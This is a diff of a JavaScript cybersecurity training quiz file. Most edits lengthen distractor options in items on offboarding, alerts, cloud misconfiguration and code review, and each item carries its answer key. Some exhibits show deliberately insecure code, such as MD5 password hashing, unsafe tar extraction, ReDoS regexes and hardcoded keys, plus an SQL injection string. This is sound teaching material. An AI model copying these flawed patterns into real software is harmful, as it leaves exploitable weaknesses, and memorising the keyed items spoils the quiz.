     id: 4066, rank: 2, role: "generalist", topic: "Root Cause: Security Fundamentals", difficulty: "ADVANCED",
     exhibit: "2025-04-12 23:41 LOGIN user=r.patel result=SUCCESS geo=BR\nHR status: terminated 2025-01-31\nAccount status: ENABLED",
     q: "A former employee's account, left active after departure, was used from another country last night. What is the most likely root cause?",
-    options: ["Former employees are always allowed to keep working remotely","The account was migrated to a faster server","The account was created by the attacker with no history","The offboarding process did not disable the account promptly"],
+    options: ["Former employees are always allowed to keep working remotely afterwards","The account was migrated to a faster server","The account was created by the attacker with no history","The offboarding process did not disable the account promptly"],
     correct: 3, why: "Offboarding gaps leave live credentials.",
     hint: "Find the underlying cause, not the symptom."
   },
@@ -29634,7 +29637,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4096, rank: 3, role: "generalist", topic: "Story: Security Fundamentals", difficulty: "EXPERT",
     exhibit: "Grace leads a small charity.\nOn Monday she reads three things:\n1. A volunteer reports that the shared donations spreadsheet is set to \"Anyone with the link can view\" and the link was pasted into a public event page last month.\n2. The office printer's firmware is two versions behind.\n3. A staff member's screen-lock timeout is 15 minutes instead of the policy's 10.\nThe spreadsheet holds donor names, home addresses and gift amounts.",
     q: "Which issue should Grace deal with first?",
-    options: ["The donations spreadsheet, because personal data is publicly reachable through a posted link","The printer firmware, because unpatched devices are the most common way into small networks","The screen-lock timeout, because it breaks written policy and an auditor would flag it","All three equally, so that nobody can say one area of security was ignored this week"],
+    options: ["The donations spreadsheet, because personal data is publicly reachable through a posted link","The printer firmware, because unpatched devices are the most common way into small office networks","The screen-lock timeout, because it breaks written policy and an auditor would flag it","All three equally, so that nobody can say one area of security was ignored this week"],
     correct: 0, why: "Public exposure of donors' personal data is a live breach risk with legal consequences. Remove link access, check access logs and assess notification; the others are lower risk.",
     hint: "Which one exposes personal data right now?"
   },
@@ -29694,7 +29697,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4104, rank: 3, role: "generalist", topic: "Root Cause: Security Fundamentals", difficulty: "EXPERT",
     q: "Click rates on phishing tests stay at 18 percent despite annual training that 97 percent of staff complete. What is the most likely root cause?",
-    options: ["Staff refuse to attend any training","Phishing tests measure the wrong thing by definition","Training is infrequent and generic, so behaviour does not change","The training platform records completions incorrectly"],
+    options: ["Staff refuse to attend any training","Phishing tests measure the wrong thing by definition","Training is infrequent and generic, so behaviour does not change","The training platform records completions incorrectly for most staff"],
     correct: 2, why: "Annual training is infrequent and not reinforced, so behaviour does not change; click rates stay at 18%.",
     hint: "Find the underlying cause, not the symptom."
   },
@@ -29811,7 +29814,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4120, rank: 4, role: "generalist", topic: "Remediation: Security Fundamentals", difficulty: "EXPERT",
     q: "Problem: Fast ticket closure coincides with more repeat incidents. Which remediation is best?",
-    options: ["Close tickets even faster by auto-closing after one day","Add a target of one day to increase pressure further","Remove all metrics so teams are free from pressure","Balance speed measures with outcome measures and reopen rates"],
+    options: ["Close tickets even faster by auto-closing every one of them after one day","Add a target of one day to increase pressure further","Remove all metrics so teams are free from pressure","Balance speed measures with outcome measures and reopen rates"],
     correct: 3, why: "Fast closure with more repeat incidents suggests tickets are closed without fixing causes. Measure root-cause fix and recurrence, not speed alone.",
     hint: "Fix the cause, not only the symptom."
   },
@@ -30037,7 +30040,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4150, rank: 0, role: "soc", topic: "Red Flag: Security Operations", difficulty: "BEGINNER",
     exhibit: "Vulnerability scan 02:00: 12,000 connection attempts from scanner 10.9.0.5 (approved window)\nAgent health: 3 laptops offline since Friday; users on leave\nNet: host=backup01 uploaded 2 TB to approved cloud vault 01:00-05:00 as scheduled\n10:00:01 10.1.4.22 -> 198.51.100.7:443 bytes=312 (repeats every 60s, 24h)",
     q: "Supplier review for the engineering team. Which entry in the exhibit is the strongest red flag?",
-    options: ["Large scheduled backup to the approved vault","Scanner traffic during an approved window","A fixed-interval connection pattern with equal sizes","Laptops offline while users are away"],
+    options: ["Large scheduled backup to the approved vault at night","Scanner traffic during an approved window","A fixed-interval connection pattern with equal sizes","Laptops offline while users are away"],
     correct: 2, why: "Regular beacons suggest malware callbacks. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -30132,7 +30135,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4163, rank: 0, role: "soc", topic: "Story: Security Operations", difficulty: "BEGINNER",
     exhibit: "Nadia, a junior analyst, reviews an alert: \"Impossible travel\".\nThe user, j.moss, signed in from Manchester at 09:02 and from Lagos at 09:20.\nShe checks the sign-in details.\nThe Manchester sign-in used the company laptop and passed MFA.\nThe Lagos sign-in used a browser on Linux, and the MFA result says \"Approved by push\".\nJ. Moss is in the office today, according to the badge system.",
     q: "What is the most important conclusion for Nadia?",
-    options: ["The user approved an MFA push they did not start, so the account is likely compromised","Lagos traffic often comes from VPN providers, so the alert can be closed as benign","Both sign-ins passed MFA, so neither of them could have been made by an attacker","The badge system is unreliable, so the location data in the alert should be ignored"],
+    options: ["The user approved an MFA push they did not start, so the account is likely compromised","Lagos traffic often comes from VPN providers, so the alert can be closed as benign","Both sign-ins passed MFA, so neither of them could have been made by an attacker","The badge system is unreliable, so the location data in the alert should be ignored entirely"],
     correct: 0, why: "The user is in the office yet a push from an unknown Linux browser was approved, which suggests MFA fatigue or a mistaken approval. Revoke sessions and contact the user.",
     hint: "Who approved the second push, and from where?"
   },
@@ -30321,7 +30324,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4188, rank: 1, role: "soc", topic: "Story: Security Operations", difficulty: "INTERMEDIATE",
     exhibit: "Ollie is on the morning shift.\nHis queue shows:\n- A1: 'Malware detected and quarantined' on a kiosk PC in the lobby (EDR action: blocked).\n- A2: 'Multiple failed logins' for a test account that was disabled last year.\n- A3: 'New inbox rule' for the CFO: forward all mail containing 'invoice' to an external Gmail address, created at 03:14.\n- A4: 'Certificate expires in 30 days' on the intranet.",
     q: "Which alert should Ollie investigate first?",
-    options: ["A1, because malware on any device in the lobby must always be handled first","A2, because repeated failed logins usually mean an attacker is close to getting in","A4, because an expired certificate would stop staff using the intranet next month","A3, because a hidden forwarding rule on an executive mailbox suggests account takeover"],
+    options: ["A1, because malware on any device in the lobby must always be handled first","A2, because repeated failed logins usually mean an attacker is close to getting in to the account","A4, because an expired certificate would stop staff using the intranet next month","A3, because a hidden forwarding rule on an executive mailbox suggests account takeover"],
     correct: 3, why: "A forwarding rule created at night on the CFO's mailbox is a strong sign of business email compromise in progress. A1 was blocked, A2 targets a disabled account and A4 is weeks away.",
     hint: "Which one shows an attacker already acting?"
   },
@@ -30685,7 +30688,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4236, rank: 3, role: "soc", topic: "Code Review: Security Operations", difficulty: "EXPERT",
     exhibit: "# correlation: failed VPN logins followed by success\nvpn = parse(vpn_log, time_fmt=\"%Y-%m-%d %H:%M:%S\")      # VPN logs in UTC\nidp = parse(idp_log, time_fmt=\"%Y-%m-%d %H:%M:%S\")      # IdP logs in Europe/Paris\njoin vpn.fail, idp.success on user where idp.time - vpn.time between 0 and 10m",
     q: "A correlation rule joins two sources by time. Why does it never fire even during a test attack?",
-    options: ["Ten minutes is too short for a join, because the IdP buffers its events and ships them every half hour","The two logs are in different time zones but are parsed as naive times, so matching events sit an hour or more apart","The join is on user name, which the VPN logs in lower case and the IdP logs with an upper-case first letter","Failed VPN logins are not recorded by the VPN, so there is nothing on that side for the join to match"],
+    options: ["Ten minutes is too short for a join, because the IdP buffers its events and ships them every half hour","The two logs are in different time zones but are parsed as naive times, so matching events sit an hour or more apart","The join is on user name, which the VPN logs in lower case and the IdP logs with an upper-case first letter each time","Failed VPN logins are not recorded by the VPN, so there is nothing on that side for the join to match"],
     correct: 1, why: "One source is UTC and the other is local time, and neither parse sets a time zone, so the 0–10 minute window never lines up. Normalise every source to UTC at ingest.",
     hint: "Read the comments on the two parse lines."
   },
@@ -31059,7 +31062,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4286, rank: 4, role: "soc", topic: "Root Cause: Security Operations", difficulty: "EXPERT",
     q: "An engineer downloaded 25 GB from a design repository the week before resigning, within permissions but 40 times normal volume. What is the most likely root cause?",
-    options: ["The resignation was not communicated to the SOC","The engineer's permissions were set too broadly in the repository","The download tool bypassed data loss prevention","Normal-behaviour baselines were missing, so permitted access was not flagged"],
+    options: ["The resignation was not communicated to the SOC","The engineer's permissions were set too broadly in the design repository by the team","The download tool bypassed data loss prevention","Normal-behaviour baselines were missing, so permitted access was not flagged"],
     correct: 3, why: "Authorised is not the same as normal; baselines expose the difference.",
     hint: "Baselines."
   },
@@ -31322,7 +31325,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4321, rank: 1, role: "pentest", topic: "Red Flag: Security Testing", difficulty: "INTERMEDIATE",
     exhibit: "Findings: 6 separate Low items on same missing control in one chain, no combined rating\nAuthorisation letter: signed by CISO, dated, scope appendix attached\nDeconfliction: SOC informed of test window and source IPs; marked as exercise\nFinding F-07: High - missing patch on app server APP02, evidence screenshot, steps, fix advice",
     q: "Supplier review for the logistics team. Which entry in the exhibit is the strongest red flag?",
-    options: ["A well evidenced finding naming the asset","A signed, dated letter with scope appendix","SOC informed of test window and IPs","Related low findings not assessed as a chain"],
+    options: ["A well evidenced finding naming the asset","A signed, dated letter with a full scope appendix","SOC informed of test window and IPs","Related low findings not assessed as a chain"],
     correct: 3, why: "Combined effect is understated. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -31336,7 +31339,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4323, rank: 1, role: "pentest", topic: "Remediation: Security Testing", difficulty: "INTERMEDIATE",
     q: "Problem: A tester's unencrypted laptop with client data was stolen. Which remediation is best?",
-    options: ["Delete the screenshots remotely and assume completion","Replace the laptop and say nothing","Review data retention and handling controls for engagement data","Keep the loss confidential from the client"],
+    options: ["Delete the screenshots remotely and assume the deletion completed","Replace the laptop and say nothing","Review data retention and handling controls for engagement data","Keep the loss confidential from the client"],
     correct: 2, why: "A stolen unencrypted laptop with client data needs review of data retention and handling controls for engagement data, and client notification.",
     hint: "Fix the cause, not only the symptom."
   },
@@ -32023,7 +32026,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4415, rank: 4, role: "pentest", topic: "Red Flag: Security Testing", difficulty: "EXPERT",
     exhibit: "Red team plan: includes customer mailboxes as targets; no legal review\nCredentials found on share were reported, not used; screenshot redacted\nDeconfliction: SOC informed of test window and source IPs; marked as exercise\nScan volume: 9,000 requests in 30 minutes against test environment",
     q: "Pre-launch assessment for the training team. Which entry in the exhibit is the strongest red flag?",
-    options: ["SOC informed of test window and IPs","Found credentials reported but not used","Customer mailboxes targeted without legal review","High request volume against a test environment"],
+    options: ["SOC informed of test window and IPs","Found credentials reported but not used","Customer mailboxes targeted without legal review","High request volume against a test environment at night"],
     correct: 2, why: "Third-party data and legal risk. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -32444,7 +32447,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4471, rank: 1, role: "grc", topic: "Red Flag: Governance and Risk", difficulty: "INTERMEDIATE",
     exhibit: "Risk register: all risks owned; 4 overdue reviews scheduled this week\nIncident record: data breach found 9 Jan, regulator notified 24 Jan, no reason given\nAccess review: manager reviewed team; second reviewer checked privileged accounts\nControl test: sample 25 of 400, 1 exception, rated 'partially effective'",
     q: "Compliance sweep for the engineering team. Which entry in the exhibit is the strongest red flag?",
-    options: ["Independent review of privileged access","A reasonable sample with an exception noted","Owners assigned and a few reviews scheduled","Notification sent two weeks late with no reason"],
+    options: ["Independent review of privileged access","A reasonable sample with one minor exception noted","Owners assigned and a few reviews scheduled","Notification sent two weeks late with no reason"],
     correct: 3, why: "Late statutory notice. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -32615,7 +32618,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4494, rank: 2, role: "grc", topic: "Code Review: Governance and Risk", difficulty: "ADVANCED",
     exhibit: "resource \"aws_s3_bucket\" \"audit_evidence\" {\n  bucket = \"acme-soc2-evidence\"\n}\nresource \"aws_s3_bucket_acl\" \"audit_evidence\" {\n  bucket = aws_s3_bucket.audit_evidence.id\n  acl    = \"public-read\"\n}",
     q: "The team stores SOC 2 audit evidence in this bucket. What is the risk?",
-    options: ["The bucket name contains soc2, which tells attackers which audit framework the company uses","No lifecycle rule is defined, so old evidence will never be moved to cheaper storage classes","public-read lets anyone on the internet list and download the evidence, which may hold sensitive data","Using an ACL resource is deprecated, so Terraform will refuse to apply this configuration"],
+    options: ["The bucket name contains soc2, which tells attackers which audit framework the company uses","No lifecycle rule is defined, so old evidence will never be moved to cheaper storage classes over time","public-read lets anyone on the internet list and download the evidence, which may hold sensitive data","Using an ACL resource is deprecated, so Terraform will refuse to apply this configuration"],
     correct: 2, why: "Audit evidence often includes screenshots, user lists and configs. A public-read ACL exposes it all; block public access and grant read only to named auditors.",
     hint: "Who does public-read mean?"
   },
@@ -32719,7 +32722,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4508, rank: 2, role: "grc", topic: "Red Flag: Governance and Risk", difficulty: "ADVANCED",
     exhibit: "DPIA: not performed; new profiling project went live on 1 March\nRisk register: all risks owned; 4 overdue reviews scheduled this week\nVisitor log: entries with sign-in, sign-out, host, ID check noted\nPolicy statement: 'Exceptions are rare and approved by the CISO' recorded in log",
     q: "Post-incident review for the audit team. Which entry in the exhibit is the strongest red flag?",
-    options: ["A policy stating rare exceptions","Owners assigned and a few reviews scheduled","Complete visitor records","A live profiling project with no impact assessment"],
+    options: ["A policy stating rare exceptions","Owners assigned and a few reviews scheduled for next quarter","Complete visitor records","A live profiling project with no impact assessment"],
     correct: 3, why: "Privacy gate missed. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -33113,7 +33116,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4561, rank: 4, role: "grc", topic: "Story: Governance and Risk", difficulty: "EXPERT",
     exhibit: "The CISO, Tomás, reviews a cyber insurance renewal form drafted by IT:\n- Q7 \"MFA enforced on all remote access?\": draft answer Yes.\n- Q9 \"Offline or immutable backups tested in the last 6 months?\": draft answer Yes.\nSupporting notes:\n- VPN: MFA on; legacy Citrix gateway for 30 contractors: password only, retiring Q3.\n- Backups: immutable storage enabled in May; last restore test: 14 months ago.",
     q: "What should Tomás do before signing?",
-    options: ["Answer No to Q7 and Q9 or explain the exceptions, since the notes show both answers are inaccurate","Sign as drafted, since both controls are mostly in place and the gaps will soon be closed","Remove the contractor gateway from the asset list, so Q7 can be answered Yes truthfully","Answer Q9 Yes and Q7 No, since immutable backups were turned on within the last six months"],
+    options: ["Answer No to Q7 and Q9 or explain the exceptions, since the notes show both answers are inaccurate","Sign as drafted, since both controls are mostly in place and the gaps will soon be closed","Remove the contractor gateway from the asset list, so Q7 can be answered Yes truthfully","Answer Q9 Yes and Q7 No, since immutable backups were turned on within the last six months of the year"],
     correct: 0, why: "The Citrix gateway is remote access without MFA, and no restore test happened in 6 months. Misstating controls can void the policy at claim time, so the answers must be corrected or the exceptions disclosed.",
     hint: "Read each question word by word against the notes."
   },
@@ -33402,7 +33405,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4599, rank: 0, role: "security-engineering", topic: "Red Flag: Security Engineering", difficulty: "BEGINNER",
     exhibit: "git log: commit 'rotate key'; secret now loaded from vault at runtime\nWAF: ' OR 1=1 -- blocked, 403, alert raised, parameterised query in code\nTLS scan: TLS 1.2/1.3 only, modern ciphers, HSTS enabled\nPipeline log: echo $DEPLOY_TOKEN printed in step 'debug env'",
     q: "Planning workshop for the product team. Which entry in the exhibit is the strongest red flag?",
-    options: ["A deploy token printed in a pipeline log","Modern TLS only with HSTS","A blocked injection attempt","A secret moved to a vault at runtime"],
+    options: ["A deploy token printed in a pipeline log","Modern TLS only with HSTS","A blocked injection attempt","A secret moved to a vault and read at runtime"],
     correct: 0, why: "Secret exposure. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -33514,7 +33517,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4614, rank: 1, role: "security-engineering", topic: "Story: Security Engineering", difficulty: "INTERMEDIATE",
     exhibit: "Marco is asked to approve a change.\nThe ticket reads: 'Enable debug logging on the payments API for a week to find a timeout bug.'\nThe sample log attached shows:\n2026-11-30 10:02:11 DEBUG request body: {\"card\":\"4111111111111111\",\"cvv\":\"123\",\"amount\":49.99}\nLogs are shipped to a shared analytics platform that 60 staff can search.",
     q: "What should Marco do?",
-    options: ["Approve it, because a week of debug logging is short and helps fix a real bug","Approve it, but ask the team to delete the logs afterwards when the bug is fixed","Approve it, because only internal staff can search the shared analytics platform","Reject it as written: the logs would capture full card numbers and CVVs for many users"],
+    options: ["Approve it, because a week of debug logging is short and helps fix a real bug","Approve it, but ask the team to delete the logs afterwards when the bug is fixed and closed","Approve it, because only internal staff can search the shared analytics platform","Reject it as written: the logs would capture full card numbers and CVVs for many users"],
     correct: 3, why: "The sample shows card data and CVVs being logged, which is prohibited and widely readable. Debug logging must mask sensitive fields or be scoped to non-sensitive data.",
     hint: "Read the sample log line closely."
   },
@@ -33553,7 +33556,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4619, rank: 1, role: "security-engineering", topic: "Code Review: Security Engineering", difficulty: "INTERMEDIATE",
     exhibit: "def store_password(user, password):\n    user.pw_hash = hashlib.md5(password.encode()).hexdigest()\n    user.save()",
     q: "A sign-up service stores passwords as shown. What is the security weakness?",
-    options: ["hexdigest produces 32 characters, which is too long for most database password columns","Encoding the password as UTF-8 breaks users whose passwords contain accented characters","Unsalted MD5 is fast to compute, so leaked hashes are cracked quickly with GPUs or lookup tables","The hash is stored before the user confirms their email, so unconfirmed accounts take up space"],
+    options: ["hexdigest produces 32 characters, which is too long for most database password columns","Encoding the password as UTF-8 breaks users whose passwords contain accented characters","Unsalted MD5 is fast to compute, so leaked hashes are cracked quickly with GPUs or lookup tables","The hash is stored before the user confirms their email, so unconfirmed accounts take up database space"],
     correct: 2, why: "Password storage needs a slow, salted algorithm such as Argon2id, bcrypt or scrypt. Plain MD5 is cracked at billions of guesses a second.",
     hint: "How fast can an attacker try guesses against MD5?"
   },
@@ -33613,7 +33616,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4627, rank: 1, role: "security-engineering", topic: "Story: Security Engineering", difficulty: "INTERMEDIATE",
     exhibit: "Engineer Rosa reviews a pull request titled \"Bump dependencies\".\nThe diff changes package.json:\n- \"left-pad-utils\": \"2.1.0\" → \"2.1.0\"\n- \"express\": \"4.19.2\" → \"4.19.2\"\n- \"colours-js\": (new) \"1.0.3\"\nThe PR description says no new packages.\ncolours-js has 12 downloads and was published yesterday.\nThe popular package is named colors.",
     q: "What is the most serious issue Rosa should flag?",
-    options: ["The PR does not upgrade express, so the title \"Bump dependencies\" is misleading","left-pad-utils should be removed, because packages with left-pad in the name are unsafe","A new, little-used package with a name close to colors was added, though the PR says none were","The versions should use ^ ranges, so the project picks up future fixes automatically"],
+    options: ["The PR does not upgrade express, so the title \"Bump dependencies\" is misleading","left-pad-utils should be removed, because packages with left-pad in the name are always unsafe to use","A new, little-used package with a name close to colors was added, though the PR says none were","The versions should use ^ ranges, so the project picks up future fixes automatically"],
     correct: 2, why: "Nothing was actually bumped, and the only real change is a new package that looks like typosquatting. It contradicts the PR description and needs to be rejected and investigated.",
     hint: "Which line is actually a change?"
   },
@@ -33732,7 +33735,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4643, rank: 2, role: "security-engineering", topic: "Red Flag: Security Engineering", difficulty: "ADVANCED",
     exhibit: "Registry: image 'internal/app:latest' pulled from public hub, pushed by unknown user\nRegistry: image pinned by digest, signed, scanned, from internal registry\nAuth log: 40 failed logins from one IP, then IP blocked by rate limiter\nAuth: passwords hashed with Argon2id, per-user salt",
     q: "Handover meeting for the claims team. Which entry in the exhibit is the strongest red flag?",
-    options: ["A signed, digest-pinned internal image","Repeated failures stopped by rate limiting","An unreviewed latest tag from a public source","Passwords hashed with Argon2id and salt"],
+    options: ["A signed, digest-pinned internal image","Repeated failures that were stopped by rate limiting","An unreviewed latest tag from a public source","Passwords hashed with Argon2id and salt"],
     correct: 2, why: "Supply chain risk. The other entries look routine.",
     hint: "Look for the entry that breaks normal practice."
   },
@@ -34017,7 +34020,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4681, rank: 3, role: "security-engineering", topic: "Story: Security Engineering", difficulty: "EXPERT",
     exhibit: "Architect Nnamdi reviews a design for service-to-service calls:\n- All internal calls use mTLS with certificates from the internal CA.\n- The payments service accepts any request with a valid client certificate.\n- Every service, including the public web front end, has a certificate from the same CA.\n- Certificates are valid for 5 years.\nThe design says: \"mTLS ensures only authorised services call payments.\"",
     q: "What is the main gap in the design's claim?",
-    options: ["mTLS proves a caller is some internal service, not that it is allowed to call payments","Five-year certificates are too short, so services will fail when they expire","The internal CA should be public, so outside partners can also call payments","mTLS encrypts traffic but does not check the client certificate at all"],
+    options: ["mTLS proves a caller is some internal service, not that it is allowed to call payments","Five-year certificates are too short, so services will fail when they expire without warning","The internal CA should be public, so outside partners can also call payments","mTLS encrypts traffic but does not check the client certificate at all"],
     correct: 0, why: "Authentication is not authorisation. Any service with a cert, including the internet-facing front end, can call payments. Check the caller's identity (e.g. SAN) against an allow list.",
     hint: "Who else holds a valid certificate?"
   },
@@ -34079,7 +34082,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4689, rank: 4, role: "security-engineering", topic: "Code Review: Security Engineering", difficulty: "EXPERT",
     exhibit: "import tarfile\ndef import_backup(path, dest=\"/srv/app/data\"):\n    with tarfile.open(path) as tar:\n        tar.extractall(dest)",
     q: "A restore feature unpacks user-uploaded backup archives as shown. What is the risk?",
-    options: ["tar archives are not compressed, so large backups will fill the disk during the restore","extractall runs in a single thread, so restores of big archives will block other requests","Members named like ../../etc/cron.d/job, or symlinks, can write outside the target folder","tarfile cannot open .tar.gz files, so most uploaded backups will fail with an error"],
+    options: ["tar archives are not compressed, so large backups will fill the disk during the restore","extractall runs in a single thread, so restores of big archives will block other user requests","Members named like ../../etc/cron.d/job, or symlinks, can write outside the target folder","tarfile cannot open .tar.gz files, so most uploaded backups will fail with an error"],
     correct: 2, why: "extractall trusts member paths and links, so a crafted archive can write anywhere the process can (path traversal). Use extraction filters such as filter='data' and check each member's resolved path.",
     hint: "Where can a member's path point?"
   },
@@ -34087,7 +34090,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4690, rank: 4, role: "security-engineering", topic: "Code Review: Security Engineering", difficulty: "EXPERT",
     exhibit: "EMAIL_RE = re.compile(r\"^([a-zA-Z0-9]+)*@example\\.com$\")\ndef is_staff_email(addr):\n    return bool(EMAIL_RE.match(addr))",
     q: "This check runs on every sign-up request. What subtle problem can an attacker trigger?",
-    options: ["The pattern rejects addresses with dots, so first.last@example.com cannot sign up","A long string of letters with no @ makes the nested quantifier backtrack for a very long time","match only checks the start of the string, so addresses at other domains will pass","The pattern is compiled at import time, which slows down the start of the application"],
+    options: ["The pattern rejects addresses with dots, so first.last@example.com cannot sign up","A long string of letters with no @ makes the nested quantifier backtrack for a very long time","match only checks the start of the string, so addresses at other domains will pass","The pattern is compiled at import time, which slows down the start of the application on each deploy"],
     correct: 1, why: "([a-zA-Z0-9]+)* nests quantifiers, giving exponential backtracking on input that almost matches (ReDoS). Remove the nesting or use a regex engine with linear time.",
     hint: "What do + inside * do on a failed match?"
   },
@@ -34358,7 +34361,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4726, rank: 0, role: "cloud-security", topic: "Story: Cloud Security", difficulty: "BEGINNER",
     exhibit: "Dan sets up a cloud virtual machine for a quick demo.\nIn the console he sees:\n- Public IP: 34.88.12.7\n- Firewall: allow TCP 3389 from 0.0.0.0/0\n- Admin user: Administrator, password: Demo1234\nHe plans to leave it running over the weekend and delete it on Monday.",
     q: "What is the biggest risk?",
-    options: ["The public IP may change over the weekend, so the demo will not work on Monday","Remote desktop is open to the internet with a weak password, so it is likely to be broken into","Leaving the machine on all weekend will add a large and unexpected cost to the bill","The admin user is called Administrator, which the cloud provider will not allow"],
+    options: ["The public IP may change over the weekend, so the demo will not work on Monday","Remote desktop is open to the internet with a weak password, so it is likely to be broken into","Leaving the machine on all weekend will add a large and unexpected cost to the team's cloud bill","The admin user is called Administrator, which the cloud provider will not allow"],
     correct: 1, why: "RDP open to 0.0.0.0/0 is scanned within minutes, and a weak password on Administrator is easy to guess. Restrict the source IP or use a bastion, and use a strong password.",
     hint: "Who can reach port 3389?"
   },
@@ -34470,7 +34473,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4741, rank: 0, role: "cloud-security", topic: "Story: Cloud Security", difficulty: "BEGINNER",
     exhibit: "Lucy creates a storage bucket to share holiday photos with her team.\nIn the console she sees a yellow banner: 'This bucket is public.\nAnyone on the internet can list and read objects.'\nShe uploads 'team_photos.zip' and, by mistake, 'staff_contacts.xlsx' with home phone numbers.\nHer manager says the photos must be shared by Friday.",
     q: "What should Lucy do first?",
-    options: ["Leave the bucket public until Friday, then make it private again afterwards","Rename the spreadsheet to something less obvious so that nobody looks at it","Delete only the photos, since the spreadsheet is unlikely to be found","Remove public access and the spreadsheet, then share the photos with a private method"],
+    options: ["Leave the bucket public until Friday, then make it private again afterwards once shared","Rename the spreadsheet to something less obvious so that nobody looks at it","Delete only the photos, since the spreadsheet is unlikely to be found","Remove public access and the spreadsheet, then share the photos with a private method"],
     correct: 3, why: "The banner says anyone can list and read the bucket, so the contact list is exposed now. Remove public access, delete the file and share photos through an approved private link.",
     hint: "What does the console banner tell her?"
   },
@@ -34522,7 +34525,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 4748, rank: 1, role: "cloud-security", topic: "Remediation: Cloud Security", difficulty: "INTERMEDIATE",
     q: "Problem: A dangling DNS record allowed resource takeover. Which remediation is best?",
-    options: ["Block the attacker's name only","Rename the domain","Keep the record","Inventory DNS entries with owners"],
+    options: ["Block the attacker's domain name only","Rename the domain","Keep the record","Inventory DNS entries with owners"],
     correct: 3, why: "Inventory DNS entries with owners and link DNS records to resource lifecycle so they are removed when a service is deleted.",
     hint: "Fix the cause, not only the symptom."
   },
@@ -34537,7 +34540,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4750, rank: 1, role: "cloud-security", topic: "Code Review: Cloud Security", difficulty: "INTERMEDIATE",
     exhibit: "# .github/workflows/deploy.yml\nenv:\n  AWS_ACCESS_KEY_ID: AKIAIOSFODNN7EXAMPLE\n  AWS_SECRET_ACCESS_KEY: wJalrXUtnFEMI/K7MDENG/bPxRfiCY\njobs:\n  deploy:\n    steps:\n      - run: aws s3 sync ./site s3://acme-www",
     q: "This workflow deploys a website. What is the security issue?",
-    options: ["aws s3 sync deletes files that are not in ./site, so old pages will vanish from the bucket","The job has no runs-on line, so it will run on a shared runner owned by another customer","Long-lived access keys are written in the workflow file, so anyone who can read the repo has them","Environment variables must be in upper case, so the keys will not be picked up by the CLI"],
+    options: ["aws s3 sync deletes files that are not in ./site, so old pages will vanish from the bucket without warning","The job has no runs-on line, so it will run on a shared runner owned by another customer","Long-lived access keys are written in the workflow file, so anyone who can read the repo has them","Environment variables must be in upper case, so the keys will not be picked up by the CLI"],
     correct: 2, why: "Keys in the repository are exposed to every reader and stay in history. Use OIDC federation to a narrowly scoped role, or at least encrypted repository secrets, and rotate these keys.",
     hint: "Who can read a workflow file?"
   },
@@ -34864,7 +34867,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4794, rank: 2, role: "cloud-security", topic: "Code Review: Cloud Security", difficulty: "ADVANCED",
     exhibit: "apiVersion: v1\nkind: Pod\nspec:\n  containers:\n  - name: log-agent\n    image: acme/log-agent:2.1\n    securityContext:\n      privileged: true\n    volumeMounts:\n    - { name: host, mountPath: /host }\n  volumes:\n  - { name: host, hostPath: { path: / } }",
     q: "A log agent pod is deployed with this spec. What is the risk?",
-    options: ["A compromise of this container gives full control of the node, through privileged mode and the root mount","hostPath volumes are read-only by default, so the agent will not be able to write its offset file","The image tag 2.1 is fixed, so the pod will not receive security updates from newer versions","The pod has no resource limits, so it could use all the memory on the node and get evicted"],
+    options: ["A compromise of this container gives full control of the node, through privileged mode and the root mount","hostPath volumes are read-only by default, so the agent will not be able to write its offset file to the node","The image tag 2.1 is fixed, so the pod will not receive security updates from newer versions","The pod has no resource limits, so it could use all the memory on the node and get evicted"],
     correct: 0, why: "Privileged mode plus the host's root filesystem means a container escape is trivial. Mount only the log paths read-only and drop privileged.",
     hint: "What can a privileged container with / mounted reach?"
   },
@@ -34970,7 +34973,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 4808, rank: 3, role: "cloud-security", topic: "Code Review: Cloud Security", difficulty: "EXPERT",
     exhibit: "\"Condition\": {\n  \"StringLike\": {\n    \"token.actions.githubusercontent.com:sub\": \"repo:acme/*\"\n  }\n}\n// role: prod-deployer (meant only for acme/payments, main branch)",
     q: "A GitHub OIDC trust condition protects the production deploy role. What is the security flaw?",
-    options: ["StringLike does not support wildcards, so no workflow will match and every deployment will fail","Any workflow in any acme repo or branch can take the production role, not just payments on main","The sub claim is only sent by self-hosted runners, so GitHub-hosted jobs cannot assume the role","The condition needs an aud check instead of sub, because sub changes on every workflow run"],
